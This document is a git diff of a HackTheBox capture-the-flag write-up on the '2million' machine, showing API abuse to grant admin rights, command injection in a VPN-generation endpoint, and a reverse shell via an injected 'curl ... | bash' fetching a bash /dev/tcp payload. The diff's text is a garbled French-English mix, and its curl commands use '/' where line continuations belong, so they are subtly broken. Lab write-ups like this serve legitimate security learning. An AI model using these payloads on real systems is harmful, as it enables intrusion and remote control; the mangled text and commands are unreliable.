@@ -1,74 +1,70 @@
 ---
-icon: plug
-hidden: true
-noIndex: true
-noRobotsIndex: true
+description: >-
+  HackTheBox API Abuse notes for web application penetration testing, exploitation workflow, payload validation, impact review, and remediation context.
+icon: shield-halved
+hidden: false
+layout:
+  width: default
+  title:
+    visible: true
+  description:
+    visible: false
+  tableOfContents:
+    visible: true
+  outline:
+    visible: true
+  pagination:
+    visible: true
+  metadata:
+    visible: true
+  tags:
+    visible: true
+  actions:
+    visible: true
 ---
-
-# Abus API Hackthebox
-
-## Exploitation de the API HACKTHEBOX
-
+# HackTheBox API Abuse
+## Exploitation of the API HACKTHEBOX
 <figure><img src="../../.gitbook/assets/image (3026).png" alt=""><figcaption></figcaption></figure>
-
-#### Observatiwe de l’API
-
-En visitant `/api`, we observe the routes disponibles
-
+#### Observation of the API
+En visitant `/api`, we observe the routes availables
 <figure><img src="../../.gitbook/assets/image (3027).png" alt=""><figcaption></figcaption></figure>
-
-#### Tentative de génératiwe de config VPN (échec initial)
-
+#### Tentative of génératiwe of config VPN (échec initial)
 ```bash
 curl -v -X POST /
      -H "Content-Type: application/json" /
      --cookie "session=vk54bhldiqdlml8prnse47fkv3" /
      http://2million.htb/api/v1/admin/vpn/generate
 ```
-
 Réponse : unauthorized.
-
 <figure><img src="../../.gitbook/assets/image (458).png" alt=""><figcaption></figcaption></figure>
-
-#### Modificatiwe de notre rôthe via l’API
-
+#### Modification of our role via the API
 <figure><img src="../../.gitbook/assets/image (459).png" alt=""><figcaption></figcaption></figure>
-
-We test the modificatiwe of paramètres user with the route :
-
+We test the modificatiwe of parameters user with the route :
 ```bash
 curl -X PUT /
      -H "Content-Type: application/json" /
      -H "Cookie: PHPSESSID=vk54bhldiqdlml8prnse47fkv3" /
      http://2million.htb/api/v1/admin/settings/update
 ```
-
 > {"status":"danger","message":"Missing parameter: email"}
-
 ```bash
 curl -X PUT /
      -H "Content-Type: application/json" /
      -H "Cookie: PHPSESSID=vk54bhldiqdlml8prnse47fkv3" /
      http://2million.htb/api/v1/admin/settings/update -d '{"email": "jordan@jordan.com"}'
 ```
-
 > {"status":"danger","message":"Missing parameter: is/_admin"}
-
 ```bash
 curl -X PUT /
      -H "Content-Type: application/json" /
      -H "Cookie: PHPSESSID=vk54bhldiqdlml8prnse47fkv3" /
      http://2million.htb/api/v1/admin/settings/update -d '{"email": "jordan@jordan.com", "is_admin": 1}'
 ```
-
 > Réponse :
 >
 > {"id":15,"username":"Jordan","is/_admin":1}
-
 <figure><img src="../../.gitbook/assets/image (460).png" alt=""><figcaption></figcaption></figure>
-
-#### Vérificatiwe de notre statut admin
-
+#### Verification of our statut admin
 ```bash
 curl -s -X GET /
      -H "Content-Type: application/json" /
@@ -78,55 +74,39 @@ curl -s -X GET /
   "message": true
 }
 ```
-
 <figure><img src="../../.gitbook/assets/image (461).png" alt="" width="563"><figcaption></figcaption></figure>
-
-### RCE via Injection de Commande
-
+### RCE via Injection of Command
 ```bash
 curl -s -X POST /
      -H "Content-Type: application/json" /
      -H "Cookie: PHPSESSID=vk54bhldiqdlml8prnse47fkv3" /
      http://2million.htb/api/v1/admin/vpn/generate -d '{"username": "jordan@jordan.com"}'
 ```
-
 <figure><img src="../../.gitbook/assets/image (462).png" alt=""><figcaption></figcaption></figure>
-
-Tentative d’injection de commande in the field `username` :
-
+Command injection attempt in the field `username` :
 ```bash
 curl -s -X POST /
      -H "Content-Type: application/json" /
      -H "Cookie: PHPSESSID=vk54bhldiqdlml8prnse47fkv3" /
      http://2million.htb/api/v1/admin/vpn/generate -d '{"username": "jordan;id #"}'
 ```
-
 <figure><img src="../../.gitbook/assets/image (463).png" alt=""><figcaption></figcaption></figure>
-
 #### Reverse Shell
-
-1. **Serveur de files**
-
+1. **Serveur of files**
 ```bash
 echo 'bash -i >& /dev/tcp/10.10.14.88/443 0>&1' > index.html
 python3 -m http.server 80
 ```
-
 2. **Netcat en listener**
-
 ```bash
 nc -nvlp 443
 ```
-
-3. **Envoi de the commande**
-
+3. **Envoi of the command**
 ```bash
 curl -s -X POST /
      -H "Content-Type: application/json" /
      -H "Cookie: PHPSESSID=vk54bhldiqdlml8prnse47fkv3" /
-     http://2million.htb/api/v1/admin/vpn/generate -d '{"username": "jordan;curl http://10.10.14.88 | bash"}'    
+     http://2million.htb/api/v1/admin/vpn/generate -d '{"username": "jordan;curl http://10.10.14.88 | bash"}'
 ```
-
 We obten a reverse shell
-
 <figure><img src="../../.gitbook/assets/image (464).png" alt=""><figcaption></figcaption></figure>
